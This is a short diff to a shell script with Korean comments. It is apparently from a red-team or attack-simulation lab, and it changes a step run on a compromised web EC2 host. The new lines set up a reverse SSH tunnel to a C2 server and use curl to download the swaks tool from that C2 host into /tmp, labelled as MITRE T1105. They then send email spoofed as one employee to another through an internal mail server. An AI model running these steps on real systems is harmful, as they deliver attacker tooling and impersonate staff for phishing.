@@ -44,11 +44,14 @@ echo ""
 echo "── 웹 EC2 셸에서 실행할 명령 ────────────────"
 echo ""
 cat <<'CMD'
-# swaks 설치 (웹 EC2에 없을 수 있음)
-sudo apt-get install -y -qq swaks
+# swaks 반입 — C2 HTTP에서 다운로드 (T1105 Ingress Tool Transfer)
+# Kali 사전 준비: cp /usr/bin/swaks ~/c2-http/swaks
+# C2 EC2 터널: ssh -R 8888:127.0.0.1:8888 ubuntu@$C2_EC2_EIP
+curl -s http://10.30.10.20:8888/swaks -o /tmp/swaks
+chmod +x /tmp/swaks
 
 # 메일 발송 (D-36: 웹 EC2 → hMailServer)
-swaks \
+/tmp/swaks \
   --to kang.hw@skylogis.co \
   --from "이준호 <lee.jh@skylogis.co>" \
   --server 10.20.30.10 \
